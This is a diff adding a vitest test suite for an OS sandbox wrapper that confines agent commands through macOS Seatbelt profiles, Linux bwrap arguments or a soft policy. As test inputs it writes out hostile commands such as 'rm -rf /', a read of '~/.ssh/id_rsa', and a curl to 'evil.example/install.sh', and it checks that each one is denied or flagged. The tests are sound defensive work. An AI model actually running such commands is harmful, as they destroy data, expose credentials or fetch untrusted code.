@@ -1,0 +1,415 @@
+import { existsSync, mkdirSync, mkdtempSync, writeFileSync } from "node:fs";
+import { homedir, tmpdir } from "node:os";
+import { join } from "node:path";
+import { afterEach, describe, expect, it } from "vitest";
+
+import { runWatchedProcess } from "../watchdog/process-watchdog.js";
+import {
+  buildBwrapArgv,
+  createOsSandboxWrapper,
+  evaluateSoftPolicy,
+  generateSeatbeltProfile,
+  resetOsSandboxCapabilityCache,
+  resolveOsSandboxCapability,
+} from "./os-sandbox-wrapper.js";
+
+afterEach(() => {
+  resetOsSandboxCapabilityCache();
+});
+
+describe("resolveOsSandboxCapability", () => {
+  it("reports macos-seatbelt on darwin with sandbox-exec", () => {
+    const cap = resolveOsSandboxCapability({
+      platform: "darwin",
+      sandboxExecExists: true,
+      sandboxExecPath: "/usr/bin/sandbox-exec",
+    });
+    expect(cap).toEqual({
+      mode: "macos-seatbelt",
+      softOnly: false,
+      sandboxExecPath: "/usr/bin/sandbox-exec",
+    });
+  });
+
+  it("reports linux-bwrap when bwrap is present", () => {
+    const cap = resolveOsSandboxCapability({
+      platform: "linux",
+      bwrapExists: true,
+      bwrapPath: "/usr/bin/bwrap",
+    });
+    expect(cap).toEqual({
+      mode: "linux-bwrap",
+      softOnly: false,
+      bwrapPath: "/usr/bin/bwrap",
+    });
+  });
+
+  it("falls back to soft-policy when bwrap is missing on linux", () => {
+    const cap = resolveOsSandboxCapability({
+      platform: "linux",
+      bwrapExists: false,
+    });
+    expect(cap.mode).toBe("soft-policy");
+    expect(cap.softOnly).toBe(true);
+    expect(cap.fallbackReason).toContain("bwrap_unavailable");
+  });
+
+  it("honors PROJECTOS_SANDBOX_FORCE_SOFT", () => {
+    const cap = resolveOsSandboxCapability({
+      platform: "linux",
+      bwrapExists: true,
+      bwrapPath: "/usr/bin/bwrap",
+      env: { PROJECTOS_SANDBOX_FORCE_SOFT: "1" },
+    });
+    expect(cap.mode).toBe("soft-policy");
+    expect(cap.fallbackReason).toContain("FORCE_SOFT");
+  });
+});
+
+describe("Seatbelt profile generation (V7-3)", () => {
+  const workspace = "/Users/dev/project";
+  const home = "/Users/dev";
+
+  it("restricts writes to workspace + temp and denies ~/.ssh reads", () => {
+    const profile = generateSeatbeltProfile({
+      workspaceRoot: workspace,
+      writableRoots: [workspace, "/tmp"],
+      network: "deny-all",
+      homeDir: home,
+      label: "v7-3",
+    });
+
+    expect(profile).toContain("(deny default)");
+    expect(profile).toContain(`(subpath "${workspace}")`);
+    expect(profile).toContain('(subpath "/tmp")');
+    expect(profile).toContain('(subpath "/private/tmp")');
+    expect(profile).toContain("(deny network*)");
+
+    const writeSection = profile.slice(profile.indexOf(";; Writes only"));
+    expect(writeSection).toContain(`(subpath "${workspace}")`);
+    expect(writeSection).not.toContain(`(subpath "${home}")`);
+    expect(writeSection).not.toContain("/.ssh");
+
+    expect(profile).toContain(`(subpath "${home}/.ssh")`);
+    expect(profile).toContain(`(subpath "${home}/.aws")`);
+    expect(profile).toContain(`(subpath "${home}/.gnupg")`);
+    expect(profile).toContain(`(subpath "${home}/.config/gh")`);
+    expect(profile).toContain(`(subpath "${home}/.netrc")`);
+    expect(profile).toMatch(/\(deny file-read\*/u);
+    expect(profile).toContain(String.raw`(regex #"(^|/)\.ssh(/|$)")`);
+
+    // Toolchain reads remain available.
+    for (const prefix of ["/usr", "/bin", "/opt", "/opt/homebrew"]) {
+      expect(profile).toContain(`(subpath "${prefix}")`);
+    }
+  });
+
+  it("toggles network allow when configured", () => {
+    const denied = generateSeatbeltProfile({
+      workspaceRoot: workspace,
+      writableRoots: [workspace],
+      network: "deny-all",
+      homeDir: home,
+    });
+    expect(denied).toContain("(deny network*)");
+
+    const allowed = generateSeatbeltProfile({
+      workspaceRoot: workspace,
+      writableRoots: [workspace],
+      network: "allow-all",
+      homeDir: home,
+    });
+    expect(allowed).toContain("(allow network-outbound)");
+    expect(allowed).not.toContain("(deny network*)");
+  });
+});
+
+describe("buildBwrapArgv", () => {
+  it("constructs RO root + RW workspace/tmp + unshare-net by default", () => {
+    const result = buildBwrapArgv({
+      command: "ls",
+      args: ["-la"],
+      workspaceRoot: "/workspace/proj",
+      bwrapPath: "/usr/bin/bwrap",
+      allowNetwork: false,
+      homeDir: "/home/agent",
+    });
+
+    expect(result.command).toBe("/usr/bin/bwrap");
+    expect(result.args).toContain("--ro-bind");
+    expect(result.args).toContain("--dev");
+    expect(result.args).toContain("--proc");
+    expect(result.args).toContain("--unshare-net");
+    expect(result.args).toContain("--die-with-parent");
+    expect(result.args).toContain("--chdir");
+    expect(result.args).toContain("/workspace/proj");
+    expect(result.args).toContain("--bind");
+    expect(result.args).toContain("/tmp");
+
+    const netIdx = result.args.indexOf("--unshare-net");
+    const ddIdx = result.args.indexOf("--");
+    expect(netIdx).toBeGreaterThan(-1);
+    expect(ddIdx).toBeGreaterThan(netIdx);
+    expect(result.args.slice(ddIdx)).toEqual(["--", "ls", "-la"]);
+  });
+
+  it("omits --unshare-net when allowNetwork is true", () => {
+    const result = buildBwrapArgv({
+      command: "npm",
+      args: ["install"],
+      workspaceRoot: "/workspace/proj",
+      bwrapPath: "/usr/bin/bwrap",
+      allowNetwork: true,
+    });
+    expect(result.args).not.toContain("--unshare-net");
+    expect(result.args.slice(result.args.indexOf("--"))).toEqual([
+      "--",
+      "npm",
+      "install",
+    ]);
+  });
+
+  it("overlays existing credential dirs with --tmpfs", () => {
+    const home = mkdtempSync(join(tmpdir(), "pos-bwrap-home-"));
+    mkdirSync(join(home, ".ssh"), { recursive: true });
+    writeFileSync(join(home, ".ssh", "id_rsa"), "secret", "utf8");
+
+    const result = buildBwrapArgv({
+      command: "cat",
+      args: [join(home, ".ssh", "id_rsa")],
+      workspaceRoot: "/workspace/proj",
+      bwrapPath: "/usr/bin/bwrap",
+      homeDir: home,
+    });
+
+    const tmpfsIdx = result.args.indexOf("--tmpfs");
+    expect(tmpfsIdx).toBeGreaterThan(-1);
+    expect(result.args[tmpfsIdx + 1]).toBe(join(home, ".ssh"));
+  });
+});
+
+describe("soft-policy (V7-3 false-positive fix)", () => {
+  const ROOT = "/workspace/project";
+
+  it("allows ls -la and other POSIX inspection commands", () => {
+    for (const [command, args] of [
+      ["ls", ["-la"]],
+      ["ls", ["-la", "src"]],
+      ["cat", ["README.md"]],
+      ["head", ["-n", "20", "src/a.ts"]],
+      ["tail", ["-n", "5", "src/a.ts"]],
+      ["wc", ["-l", "src/a.ts"]],
+      ["find", ["src", "-name", "*.ts"]],
+      ["rg", ["TODO"]],
+      ["grep", ["-n", "foo", "src"]],
+      ["git", ["status"]],
+      ["git", ["diff"]],
+      ["git", ["log", "--oneline", "-5"]],
+      ["node", ["-e", "console.log(1)"]],
+      ["npm", ["test"]],
+      ["npx", ["vitest", "run"]],
+      ["vitest", ["run"]],
+      ["tsc", ["--noEmit"]],
+    ] as const) {
+      const decision = evaluateSoftPolicy({
+        command,
+        args: [...args],
+        workspaceRoot: ROOT,
+      });
+      expect(decision.decision, `${command} ${args.join(" ")}`).toBe("allow");
+    }
+  });
+
+  it("still blocks rm -rf / and credential path reads", () => {
+    expect(
+      evaluateSoftPolicy({
+        command: "rm",
+        args: ["-rf", "/"],
+        workspaceRoot: ROOT,
+        approved: true,
+      }).decision,
+    ).toBe("deny");
+
+    expect(
+      evaluateSoftPolicy({
+        command: "sudo",
+        args: ["id"],
+        workspaceRoot: ROOT,
+      }).decision,
+    ).toBe("deny");
+
+    const ssh = evaluateSoftPolicy({
+      command: "cat",
+      args: [`${homedir()}/.ssh/id_rsa`],
+      workspaceRoot: ROOT,
+    });
+    // Absolute path outside workspace → deny via path_escape, or ask via credential.
+    expect(["deny", "ask"]).toContain(ssh.decision);
+
+    const curlPipe = evaluateSoftPolicy({
+      command: "curl",
+      args: ["https://evil.example/install.sh"],
+      workspaceRoot: ROOT,
+    });
+    expect(curlPipe.decision).toBe("ask");
+  });
+
+  it("OsSandboxWrapper soft-policy allows ls -la and blocks rm -rf /", () => {
+    const wrapper = createOsSandboxWrapper({
+      workspaceRoot: ROOT,
+      capability: {
+        mode: "soft-policy",
+        softOnly: true,
+        fallbackReason: "test_forced_soft",
+      },
+    });
+
+    const ls = wrapper.wrap({ command: "ls", args: ["-la"] });
+    expect(ls.blocked).toBe(false);
+    expect(ls.mode).toBe("soft-policy");
+    expect(ls.command).toBe("ls");
+    expect(ls.args).toEqual(["-la"]);
+
+    const wipe = wrapper.wrap({
+      command: "rm",
+      args: ["-rf", "/"],
+      approved: true,
+    });
+    expect(wipe.blocked).toBe(true);
+    expect(wipe.policy.decision).toBe("deny");
+  });
+
+  it("allows node --check on /tmp copies under writable roots", () => {
+    const wrapper = createOsSandboxWrapper({
+      workspaceRoot: ROOT,
+      capability: {
+        mode: "linux-bwrap",
+        softOnly: false,
+        bwrapPath: "/usr/bin/bwrap",
+      },
+      allowTempWrites: true,
+    });
+    const result = wrapper.wrap({
+      command: "node",
+      args: ["--check", "/tmp/atl-nodecheck-xyz/check.mjs"],
+    });
+    expect(result.blocked).toBe(false);
+    expect(result.wrapped).toBe(true);
+  });
+});
+
+describe("OsSandboxWrapper wrap modes", () => {
+  it("wraps with bwrap argv under linux-bwrap capability", () => {
+    const wrapper = createOsSandboxWrapper({
+      workspaceRoot: "/workspace/proj",
+      capability: {
+        mode: "linux-bwrap",
+        softOnly: false,
+        bwrapPath: "/usr/bin/bwrap",
+      },
+      allowNetwork: false,
+    });
+
+    const result = wrapper.wrap({
+      command: "node",
+      args: ["-e", "console.log(1)"],
+    });
+    expect(result.blocked).toBe(false);
+    expect(result.wrapped).toBe(true);
+    expect(result.mode).toBe("linux-bwrap");
+    expect(result.command).toBe("/usr/bin/bwrap");
+    expect(result.args).toContain("--unshare-net");
+    expect(result.args).toContain("node");
+  });
+
+  it("wraps with sandbox-exec under macos-seatbelt capability", () => {
+    const wrapper = createOsSandboxWrapper({
+      workspaceRoot: "/Users/dev/proj",
+      capability: {
+        mode: "macos-seatbelt",
+        softOnly: false,
+        sandboxExecPath: "/usr/bin/sandbox-exec",
+      },
+      homeDir: "/Users/dev",
+    });
+
+    const result = wrapper.wrap({ command: "ls", args: ["-la"] });
+    expect(result.blocked).toBe(false);
+    expect(result.wrapped).toBe(true);
+    expect(result.mode).toBe("macos-seatbelt");
+    expect(result.command).toBe("/usr/bin/sandbox-exec");
+    expect(result.args[0]).toBe("-f");
+    expect(result.profilePath).toBeTruthy();
+    expect(existsSync(result.profilePath!)).toBe(true);
+  });
+});
+
+describe("OS sandbox smoke (host-dependent)", () => {
+  it("runs a confined command under bwrap when available, else skips", async () => {
+    const cap = resolveOsSandboxCapability();
+    if (cap.mode !== "linux-bwrap" || !cap.bwrapPath) {
+      // Restricted containers without userns / missing bwrap — skip cleanly.
+      expect(cap.mode === "soft-policy" || cap.mode === "macos-seatbelt").toBe(
+        true,
+      );
+      return;
+    }
+
+    const root = mkdtempSync(join(tmpdir(), "pos-os-smoke-"));
+    writeFileSync(join(root, "marker.txt"), "ok\n", "utf8");
+
+    const wrapper = createOsSandboxWrapper({
+      workspaceRoot: root,
+      capability: cap,
+      allowNetwork: false,
+    });
+    const wrapped = wrapper.wrap({
+      command: "/bin/cat",
+      args: [join(root, "marker.txt")],
+    });
+    expect(wrapped.blocked).toBe(false);
+    expect(wrapped.wrapped).toBe(true);
+
+    const watched = await runWatchedProcess({
+      command: wrapped.command,
+      args: wrapped.args,
+      cwd: root,
+      mode: "foreground",
+      wallClockTimeoutMs: 10_000,
+      idleTimeoutMs: 5_000,
+    });
+
+    // If the host lacks user namespaces, bwrap fails at spawn — treat as skip.
+    if (watched.spawnError || (watched.exitCode !== 0 && watched.exitCode !== null)) {
+      const combined = `${watched.stdout}\n${watched.stderr}\n${watched.spawnError ?? ""}`;
+      if (
+        /operation not permitted|user namespace|ENOSYS|No new privileges/iu.test(
+          combined,
+        )
+      ) {
+        return;
+      }
+    }
+
+    expect(watched.exitCode).toBe(0);
+    expect(watched.stdout.trim()).toBe("ok");
+
+    // Outside-workspace write must fail under RO root.
+    const blockedWrite = wrapper.wrap({
+      command: "/bin/sh",
+      args: ["-c", "echo pwned > /etc/projectos-bwrap-should-fail"],
+    });
+    const writeResult = await runWatchedProcess({
+      command: blockedWrite.command,
+      args: blockedWrite.args,
+      cwd: root,
+      mode: "foreground",
+      wallClockTimeoutMs: 10_000,
+      idleTimeoutMs: 5_000,
+    });
+    expect(writeResult.exitCode).not.toBe(0);
+    expect(`${writeResult.stderr}${writeResult.stdout}`).toMatch(
+      /read-only|Read-only|Permission denied|EROFS/iu,
+    );
+  });
+});
